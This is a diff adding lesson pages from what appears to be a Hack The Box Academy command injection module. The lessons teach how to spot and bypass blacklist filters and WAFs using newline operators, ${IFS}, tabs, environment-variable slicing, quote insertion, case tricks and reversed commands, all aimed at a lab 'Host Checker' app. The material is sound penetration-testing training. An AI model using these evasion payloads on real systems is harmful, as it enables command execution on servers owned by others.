+<td><code>../</code> <code>..\\</code> <code>%00</code></td>
+</tr>
+<tr>
+<td>Object Injection</td>
+<td><code>;</code> <code>&amp;</code> <code>|</code></td>
+</tr>
+<tr>
+<td>XQuery Injection</td>
+<td><code>'</code> <code>;</code> <code>--</code> <code>/* */</code></td>
+</tr>
+<tr>
+<td>Shellcode Injection</td>
+<td><code>\x</code> <code>\u</code> <code>%u</code> <code>%n</code></td>
+</tr>
+<tr>
+<td>Header Injection</td>
+<td><code>\n</code> <code>\r\n</code> <code>\t</code> <code>%0d</code> <code>%0a</code> <code>%09</code></td>
+</tr>
+</tbody>
+</table></div><p>Keep in mind that this table is incomplete, and many other options and operators are possible. It also highly depends on the environment we are working with and testing.</p>
+<p>In this module, we are mainly dealing with direct command injections, in which our input goes directly into the system command, and we are receiving the output of the command. For more on advanced command injections, like indirect injections or blind injection, you may refer to the <a href="https://academy.hackthebox.com/course/preview/whitebox-pentesting-101-command-injection" target="_blank" rel="noopener noreferrer">Whitebox Pentesting 101: Command Injection</a> module, which covers advanced injections methods and many other topics.</p>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Identifying Filters<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>As we have seen in the previous section, even if developers attempt to secure the web application against injections, it may still be exploitable if it was not securely coded. Another type of injection mitigation is utilizing blacklisted characters and words on the back-end to detect injection attempts and deny the request if any request contained them. Yet another layer on top of this is utilizing Web Application Firewalls (WAFs), which may have a broader scope and various methods of injection detection and prevent various other attacks like SQL injections or XSS attacks.</p>
+<p>This section will look at a few examples of how command injections may be detected and blocked and how we can identify what is being blocked.</p>
+<hr>
+<h2 id="section-5-h2-1" class="anchored">Filter/WAF Detection</h2>
+<p>Let us start by visiting the web application in the exercise at the end of this section. We see the same <code>Host Checker</code> web application we have been exploiting, but now it has a few mitigations up its sleeve. We can see that if we try the previous operators we tested, like (<code>;</code>, <code>&amp;&amp;</code>, <code>||</code>), we get the error message <code>invalid input</code>:
+<img class="md-image" src="../../assets/media/16/16f33f9278e27653.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1+%3b+whoami'. The response displays a Host Checker form with '127.0.0.1' entered and an 'Invalid input' message." width="1422" height="485" loading="lazy" decoding="async" data-full="../../assets/media/16/16f33f9278e27653.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1+%3b+whoami'. The response displays a Host Checker form with '127.0.0.1' entered and an 'Invalid input' message."></p>
+<p>This indicates that something we sent triggered a security mechanism in place that denied our request. This error message can be displayed in various ways. In this case, we see it in the field where the output is displayed, meaning that it was detected and prevented by the <code>PHP</code> web application itself. <code>If the error message displayed a different page, with information like our IP and our request, this may indicate that it was denied by a WAF</code>.</p>
+<p>Let us check the payload we sent:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">127.0.0.1; <span class="hljs-built_in">whoami</span>
+</code></pre></div><p>Other than the IP (which we know is not blacklisted), we sent:</p>
+<ol>
+<li>A semi-colon character <code>;</code></li>
+<li>A space character <code> </code></li>
+<li>A <code>whoami</code> command</li>
+</ol>
+<p>So, the web application either <code>detected a blacklisted character</code> or <code>detected a blacklisted command</code>, or both. So, let us see how to bypass each.</p>
+<hr>
+<h2 id="section-5-h2-2" class="anchored">Blacklisted Characters</h2>
+<p>A web application may have a list of blacklisted characters, and if the command contains them, it would deny the request. The <code>PHP</code> code may look something like the following:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$blacklist</span> = [<span class="hljs-string">'&amp;'</span>, <span class="hljs-string">'|'</span>, <span class="hljs-string">';'</span>, ...SNIP...];
+<span class="hljs-keyword">foreach</span> (<span class="hljs-variable">$blacklist</span> <span class="hljs-keyword">as</span> <span class="hljs-variable">$character</span>) {
+    <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">strpos</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'ip'</span>], <span class="hljs-variable">$character</span>) !== <span class="hljs-literal">false</span>) {
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Invalid input"</span>;
+    }
+}
+</code></pre></div><p>If any character in the string we sent matches a character in the blacklist, our request is denied. Before we start our attempts at bypassing the filter, we should try to identify which character caused the denied request.</p>
+<hr>
+<h2 id="section-5-h2-3" class="anchored">Identifying Blacklisted Character</h2>
+<p>Let us reduce our request to one character at a time and see when it gets blocked. We know that the (<code>127.0.0.1</code>) payload does work, so let us start by adding the semi-colon (<code>127.0.0.1;</code>):
+<img class="md-image" src="../../assets/media/ef/efb2cb2ec39ad27f.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%3b'. The response displays HTML for a Host Checker form with an 'Invalid input' message." width="1173" height="480" loading="lazy" decoding="async" data-full="../../assets/media/ef/efb2cb2ec39ad27f.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%3b'. The response displays HTML for a Host Checker form with an 'Invalid input' message."></p>
+<p>We still get an <code>invalid input</code>, error meaning that a semi-colon is blacklisted. So, let's see if all of the injection operators we discussed previously are blacklisted.</p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Bypassing Space Filters<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>There are numerous ways to detect injection attempts, and there are multiple methods to bypass these detections. We will be demonstrating the concept of detection and how bypassing works using Linux as an example. We will learn how to utilize these bypasses and eventually be able to prevent them. Once we have a good grasp on how they work, we can go through various sources on the internet to discover other types of bypasses and learn how to mitigate them.</p>
+<hr>
+<h2 id="section-6-h2-1" class="anchored">Bypass Blacklisted Operators</h2>
+<p>We will see that most of the injection operators are indeed blacklisted. However, the new-line character is usually not blacklisted, as it may be needed in the payload itself. We know that the new-line character works in appending our commands both in Linux and on Windows, so let's try using it as our injection operator:
+<img class="md-image" src="../../assets/media/67/67210eae4839d212.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1." width="1255" height="477" loading="lazy" decoding="async" data-full="../../assets/media/67/67210eae4839d212.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1."></p>
+<p>As we can see, even though our payload did include a new-line character, our request was not denied, and we did get the output of the ping command, <code>which means that this character is not blacklisted, and we can use it as our injection operator</code>. Let us start by discussing how to bypass a commonly blacklisted character - a space character.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Bypass Blacklisted Spaces</h2>
+<p>Now that we have a working injection operator, let us modify our original payload and send it again as (<code>127.0.0.1%0a whoami</code>):
+<img class="md-image" src="../../assets/media/26/2693a9b6a1e887e0.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a+whoami'. The response displays HTML for a Host Checker form and an 'Invalid input' message." width="1085" height="480" loading="lazy" decoding="async" data-full="../../assets/media/26/2693a9b6a1e887e0.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a+whoami'. The response displays HTML for a Host Checker form and an 'Invalid input' message."></p>
+<p>As we can see, we still get an <code>invalid input</code> error message, meaning that we still have other filters to bypass. So, as we did before, let us only add the next character (which is a space) and see if it caused the denied request:
+<img class="md-image" src="../../assets/media/80/8000043cf67a7711.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a+whoami'. The response displays HTML for a Host Checker form and an 'Invalid input' message." width="1081" height="481" loading="lazy" decoding="async" data-full="../../assets/media/80/8000043cf67a7711.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a+whoami'. The response displays HTML for a Host Checker form and an 'Invalid input' message."></p>
+<p>As we can see, the space character is indeed blacklisted as well. A space is a commonly blacklisted character, especially if the input should not contain any spaces, like an IP, for example. Still, there are many ways to add a space character without actually using the space character!</p>
+<h4>Using Tabs</h4>
+<p>Using tabs (%09) instead of spaces is a technique that may work, as both Linux and Windows accept commands with tabs between arguments, and they are executed the same. So, let us try to use a tab instead of the space character (<code>127.0.0.1%0a%09</code>) and see if our request is accepted:
+<img class="md-image" src="../../assets/media/bc/bc34c06b986272ef.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a%09'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1." width="1255" height="480" loading="lazy" decoding="async" data-full="../../assets/media/bc/bc34c06b986272ef.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a%09'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1."></p>
+<p>As we can see, we successfully bypassed the space character filter by using a tab instead. Let us see another method of replacing space characters.</p>
+<h4>Using $IFS</h4>
+<p>Using the ($IFS) Linux Environment Variable may also work since its default value is a space and a tab, which would work between command arguments. So, if we use <code>${IFS}</code> where the spaces should be, the variable should be automatically replaced with a space, and our command should work.</p>
+<p>Let us use <code>${IFS}</code> and see if it works (<code>127.0.0.1%0a${IFS}</code>):
+<img class="md-image" src="../../assets/media/6f/6f06086c20559c13.webp" alt="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a${IFS}'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1." width="1260" height="481" loading="lazy" decoding="async" data-full="../../assets/media/6f/6f06086c20559c13.webp" data-caption="Interface showing an HTTP request and response. The request includes headers like Host and User-Agent, with IP set to '127.0.0.1%0a${IFS}'. The response displays HTML for a Host Checker form and ping results for 127.0.0.1."></p>
+<p>We see that our request was not denied this time, and we bypassed the space filter again.</p>
+<h4>Using Brace Expansion</h4>
+<p>There are many other methods we can utilize to bypass space filters. For example, we can use the <code>Bash Brace Expansion</code> feature, which automatically adds spaces between arguments wrapped between braces, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">{ls,-la}
+
+total 0
+drwxr-xr-x 1 21y4d 21y4d   0 Jul 13 07:37 .
+drwxr-xr-x 1 21y4d 21y4d   0 Jul 13 13:01 ..
+</code></pre></div><p>As we can see, the command was successfully executed without having spaces in it. We can utilize the same method in command injection filter bypasses, by using brace expansion on our command arguments, like (<code>127.0.0.1%0a{ls,-la}</code>). To discover more space filter bypasses, check out the <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection#bypass-without-space" target="_blank" rel="noopener noreferrer">PayloadsAllTheThings</a> page on writing commands without spaces.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Exercise:</b> Try to look for other methods for bypassing space filters, and use them with the <code>Host Checker</code> web application to learn how they work.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Bypassing Other Blacklisted Characters<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Besides injection operators and space characters, a very commonly blacklisted character is the slash (<code>/</code>) or backslash (<code>\</code>) character, as it is necessary to specify directories in Linux or Windows. We can utilize several techniques to produce any character we want while avoiding the use of blacklisted characters.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Linux</h2>
+<p>There are many techniques we can utilize to have slashes in our payload. One such technique we can use for replacing slashes (<code>or any other character</code>) is through <code>Linux Environment Variables</code> like we did with <code>${IFS}</code>. While <code>${IFS}</code> is directly replaced with a space, there's no such environment variable for slashes or semi-colons. However, these characters may be used in an environment variable, and we can specify <code>start</code> and <code>length</code> of our string to exactly match this character.</p>
+<p>For example, if we look at the <code>$PATH</code> environment variable in Linux, it may look something like the following:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo ${PATH}
+
+/usr/local/bin:/usr/bin:/bin:/usr/games
+</code></pre></div><p>So, if we start at the <code>0</code> character, and only take a string of length <code>1</code>, we will end up with only the <code>/</code> character, which we can use in our payload:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo ${PATH:0:1}
+
+/
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> When we use the above command in our payload, we will not add <code>echo</code>, as we are only using it in this case to show the outputted character.</p>
+    </div>
+</div>
+<p>We can do the same with the <code>$HOME</code> or <code>$PWD</code> environment variables as well. We can also use the same concept to get a semi-colon character, to be used as an injection operator. For example, the following command gives us a semi-colon:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo ${LS_COLORS:10:1}
+
+;
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Exercise: Try to understand how the above command resulted in a semi-colon, and then use it in the payload to use it as an injection operator. Hint: The <code>printenv</code> command prints all environment variables in Linux, so you can look which ones may contain useful characters, and then try to reduce the string to that character only.</p>
+    </div>
+</div>
+<p>So, let's try to use environment variables to add a semi-colon and a space to our payload (<code>127.0.0.1${LS_COLORS:10:1}${IFS}</code>) as our payload, and see if we can bypass the filter:
+<img class="md-image" src="../../assets/media/98/98f875f2bd1341e9.webp" alt="Screenshot of a web application interface showing a POST request to 127.0.0.1 with headers and a payload containing a potential command injection. The response section displays HTML code for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1." width="1247" height="482" loading="lazy" decoding="async" data-full="../../assets/media/98/98f875f2bd1341e9.webp" data-caption="Screenshot of a web application interface showing a POST request to 127.0.0.1 with headers and a payload containing a potential command injection. The response section displays HTML code for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1."></p>
+<p>As we can see, we successfully bypassed the character filter this time as well.</p>
+
+<hr>
+<h2 id="section-7-h2-2" class="anchored">Windows</h2>
+<p>The same concept works on Windows as well. For example, to produce a slash in <code>Windows Command Line (CMD)</code>, we can <code>echo</code> a Windows variable (<code>%HOMEPATH%</code> -&gt; <code>\Users\htb-student</code>), and then specify a starting position (<code>~6</code> -&gt; <code>\htb-student</code>), and finally specifying a negative end position, which in this case is the length of the username <code>htb-student</code> (<code>-11</code> -&gt; <code>\</code>) :</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; echo %HOMEPATH:~6,-11%
+
+\
+</code></pre></div><p>We can achieve the same thing using the same variables in <code>Windows PowerShell</code>. With PowerShell, a word is considered an array, so we have to specify the index of the character we need. As we only need one character, we don't have to specify the start and end positions:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$env:HOMEPATH</span>[<span class="hljs-number">0</span>]
+
+\
+
+
+<span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-variable">$env:PROGRAMFILES</span>[<span class="hljs-number">10</span>]
+<span class="hljs-built_in">PS</span> C:\htb&gt;
+</code></pre></div><p>We can also use the <code>Get-ChildItem Env:</code> PowerShell command to print all environment variables and then pick one of them to produce a character we need. <code>Try to be creative and find different commands to produce similar characters.</code></p>
+<hr>
+<h2 id="section-7-h2-3" class="anchored">Character Shifting</h2>
+<p>There are other techniques to produce the required characters without using them, like <code>shifting characters</code>. For example, the following Linux command shifts the character we pass by <code>1</code>. So, all we have to do is find the character in the ASCII table that is just before our needed character (we can get it with <code>man ascii</code>), then add it instead of <code>[</code> in the below example. This way, the last printed character would be the one we need:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">man ascii     # \ is on 92, before it is [ on 91
+echo $(tr '!-}' '"-~'&lt;&lt;&lt;[)
+
+\
+</code></pre></div><p>We can use PowerShell commands to achieve the same result in Windows, though they can be quite longer than the Linux ones.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Exercise: Try to use the the character shifting technique to produce a semi-colon <code>;</code> character. First find the character before it in the ascii table, and then use it in the above command.</p>
+    </div>
+</div>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Bypassing Blacklisted Commands<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We have discussed various methods for bypassing single-character filters. However, there are different methods when it comes to bypassing blacklisted commands. A command blacklist usually consists of a set of words, and if we can obfuscate our commands and make them look different, we may be able to bypass the filters.</p>
+<p>There are various methods of command obfuscation that vary in complexity, as we will touch upon later with command obfuscation tools. We will cover a few basic techniques that may enable us to change the look of our command to bypass filters manually.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">Commands Blacklist</h2>
+<p>We have so far successfully bypassed the character filter for the space and semi-colon characters in our payload. So, let us go back to our very first payload and re-add the <code>whoami</code> command to see if it gets executed:
+<img class="md-image" src="../../assets/media/ce/ceb7229ed2b11077.webp" alt="Screenshot of a web application interface showing a POST request to 127.0.0.1 with headers and a payload containing a command injection attempt. The response section displays HTML code for a 'Host Checker' form, allowing IP input and showing 'Invalid input' as a result." width="1171" height="481" loading="lazy" decoding="async" data-full="../../assets/media/ce/ceb7229ed2b11077.webp" data-caption="Screenshot of a web application interface showing a POST request to 127.0.0.1 with headers and a payload containing a command injection attempt. The response section displays HTML code for a 'Host Checker' form, allowing IP input and showing 'Invalid input' as a result."></p>
+<p>We see that even though we used characters that are not blocked by the web application, the request gets blocked again once we added our command. This is likely due to another type of filter, which is a command blacklist filter.</p>
+<p>A basic command blacklist filter in <code>PHP</code> would look like the following:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$blacklist</span> = [<span class="hljs-string">'whoami'</span>, <span class="hljs-string">'cat'</span>, ...SNIP...];
+<span class="hljs-keyword">foreach</span> (<span class="hljs-variable">$blacklist</span> <span class="hljs-keyword">as</span> <span class="hljs-variable">$word</span>) {
+    <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">strpos</span>(<span class="hljs-string">'$_POST['</span>ip<span class="hljs-string">']'</span>, <span class="hljs-variable">$word</span>) !== <span class="hljs-literal">false</span>) {
+        <span class="hljs-keyword">echo</span> <span class="hljs-string">"Invalid input"</span>;
+    }
+}
+</code></pre></div><p>As we can see, it is checking each word of the user input to see if it matches any of the blacklisted words. However, this code is looking for an exact match of the provided command, so if we send a slightly different command, it may not get blocked. Luckily, we can utilize various obfuscation techniques that will execute our command without using the exact command word.</p>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Linux &amp; Windows</h2>
+<p>One very common and easy obfuscation technique is inserting certain characters within our command that are usually ignored by command shells like <code>Bash</code> or <code>PowerShell</code> and will execute the same command as if they were not there. Some of these characters are a single-quote <code>'</code> and a double-quote <code>"</code>, in addition to a few others.</p>
+<p>The easiest to use are quotes, and they work on both Linux and Windows servers. For example, if we want to obfuscate the <code>whoami</code> command, we can insert single quotes between its characters, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">w<span class="hljs-string">'h'</span>o<span class="hljs-string">'am'</span>i</span>
+
+21y4d
+</code></pre></div><p>The same works with double-quotes as well:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">w<span class="hljs-string">"h"</span>o<span class="hljs-string">"am"</span>i</span>
+
+21y4d
+</code></pre></div><p>The important things to remember are that <code>we cannot mix types of quotes</code> and <code>the number of quotes must be even</code>. We can try one of the above in our payload (<code>127.0.0.1%0aw'h'o'am'i</code>) and see if it works:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/01/015297091b103d61.webp" alt="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1." width="1262" height="479" loading="lazy" decoding="async" data-full="../../assets/media/01/015297091b103d61.webp" data-caption="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1."></p>
+<p>As we can see, this method indeed works.</p>
+<hr>
+<h2 id="section-8-h2-3" class="anchored">Linux Only</h2>
+<p>We can insert a few other Linux-only characters in the middle of commands, and the <code>bash</code> shell would ignore them and execute the command. These characters include the backslash <code>\</code> and the positional parameter character <code>$@</code>. This works exactly as it did with the quotes, but in this case, <code>the number of characters do not have to be even</code>, and we can insert just one of them if we want to:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash"><span class="hljs-built_in">who</span><span class="hljs-variable">$@ami</span>
+w\ho\am\i
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Exercise: Try the above two examples in your payload, and see if they work in bypassing the command filter. If they do not, this may indicate that you may have used a filtered character. Would you be able to bypass that as well, using the techniques we learned in the previous section?</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-8-h2-4" class="anchored">Windows Only</h2>
+<p>There are also some Windows-only characters we can insert in the middle of commands that do not affect the outcome, like a caret (<code>^</code>) character, as we can see in the following example:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">C:\htb&gt; who^ami
+
+21y4d
+</code></pre></div><p>In the next section, we will discuss some more advanced techniques for command obfuscation and filter bypassing.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>Advanced Command Obfuscation<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>In some instances, we may be dealing with advanced filtering solutions, like Web Application Firewalls (WAFs), and basic evasion techniques may not necessarily work. We can utilize more advanced techniques for such occasions, which make detecting the injected commands much less likely.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Case Manipulation</h2>
+<p>One command obfuscation technique we can use is case manipulation, like inverting the character cases of a command (e.g. <code>WHOAMI</code>) or alternating between cases (e.g. <code>WhOaMi</code>). This usually works because a command blacklist may not check for different case variations of a single word, as Linux systems are case-sensitive.</p>
+<p>If we are dealing with a Windows server, we can change the casing of the characters of the command and send it. In Windows, commands for PowerShell and CMD are case-insensitive, meaning they will execute the command regardless of what case it is written in:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; WhOaMi
+
+<span class="hljs-number">21</span>y4d
+</code></pre></div><p>However, when it comes to Linux and a bash shell, which are case-sensitive, as mentioned earlier, we have to get a bit creative and find a command that turns the command into an all-lowercase word.  One working command we can use is the following:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">$(<span class="hljs-built_in">tr</span> <span class="hljs-string">"[A-Z]"</span> <span class="hljs-string">"[a-z]"</span>&lt;&lt;&lt;<span class="hljs-string">"WhOaMi"</span>)</span>
+
+21y4d
+</code></pre></div><p>As we can see, the command did work, even though the word we provided was (<code>WhOaMi</code>). This command uses <code>tr</code> to replace all upper-case characters with lower-case characters, which results in an all lower-case character command. However, if we try to use the above command with the <code>Host Checker</code> web application, we will see that it still gets blocked:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/ab/abb317a769cfd399.webp" alt="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing 'Invalid input' as a result." width="1169" height="482" loading="lazy" decoding="async" data-full="../../assets/media/ab/abb317a769cfd399.webp" data-caption="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing 'Invalid input' as a result."></p>
+<p><code>Can you guess why?</code> It is because the command above contains spaces, which is a filtered character in our web application, as we have seen before. So, with such techniques, <code>we must always be sure not to use any filtered characters</code>, otherwise our requests will fail, and we may think the techniques failed to work.</p>
+<p>Once we replace the spaces with tabs (<code>%09</code>), we see that the command works perfectly:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/8a/8a271afd8fd0bfe6.webp" alt="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data'." width="1246" height="481" loading="lazy" decoding="async" data-full="../../assets/media/8a/8a271afd8fd0bfe6.webp" data-caption="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data'."></p>
+
+<p>There are many other commands we may use for the same purpose, like the following:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">$(a=<span class="hljs-string">"WhOaMi"</span>;<span class="hljs-built_in">printf</span> %s <span class="hljs-string">"<span class="hljs-variable">${a,,}</span>"</span>)
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Exercise: Can you test the above command to see if it works on your Linux VM, and then try to avoid using filtered characters to get it working on the web application?</p>
+    </div>
+</div>
+
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Reversed Commands</h2>
+<p>Another command obfuscation technique we will discuss is reversing commands and having a command template that switches them back and executes them in real-time. In this case, we will be writing <code>imaohw</code> instead of <code>whoami</code> to avoid triggering the blacklisted command.</p>
+<p>We can get creative with such techniques and create our own Linux/Windows commands that eventually execute the command without ever containing the actual command words. First, we'd have to get the reversed string of our command in our terminal, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo 'whoami' | rev
+imaohw
+</code></pre></div><p>Then, we can execute the original command by reversing it back in a sub-shell (<code>$()</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell"><span class="hljs-meta prompt_">21y4d@htb[/htb]$ </span><span class="language-bash">$(rev&lt;&lt;&lt;<span class="hljs-string">'imaohw'</span>)</span>
+
+21y4d
+</code></pre></div><p>We see that even though the command does not contain the actual <code>whoami</code> word, it does work the same and provides the expected output. We can also test this command with our exercise, and it indeed works:</p>
+<h4>Burp POST Request</h4>
+<p><img class="md-image" src="../../assets/media/5b/5b431547ec02d674.webp" alt="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data'." width="1242" height="484" loading="lazy" decoding="async" data-full="../../assets/media/5b/5b431547ec02d674.webp" data-caption="Screenshot of a web app interface showing a POST request to 127.0.0.1 with headers and a command injection attempt. The response section displays HTML for a 'Host Checker' form, allowing IP input and showing ping results for 127.0.0.1 with user 'www-data'."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: If you wanted to bypass a character filter with the above method, you'd have to reverse them as well, or include them when reversing the original command.</p>
+    </div>
+</div>
+<p>The same can be applied in <code>Windows.</code> We can first reverse a string, as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-string">"whoami"</span>[-<span class="hljs-number">1</span><span class="hljs-type">..</span>-<span class="hljs-number">20</span>] <span class="hljs-operator">-join</span> <span class="hljs-string">''</span>
+
+imaohw
+</code></pre></div><p>We can now use the below command to execute a reversed string with a PowerShell sub-shell (<code>iex "$()"</code>), as follows:</p>
+<div class="code-block"><div class="code-head"><span>powershell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-powershell"><span class="hljs-built_in">PS</span> C:\htb&gt; <span class="hljs-built_in">iex</span> <span class="hljs-string">"<span class="hljs-variable">$</span>('imaohw'[-1..-20] -join '')"</span>
+
+<span class="hljs-number">21</span>y4d
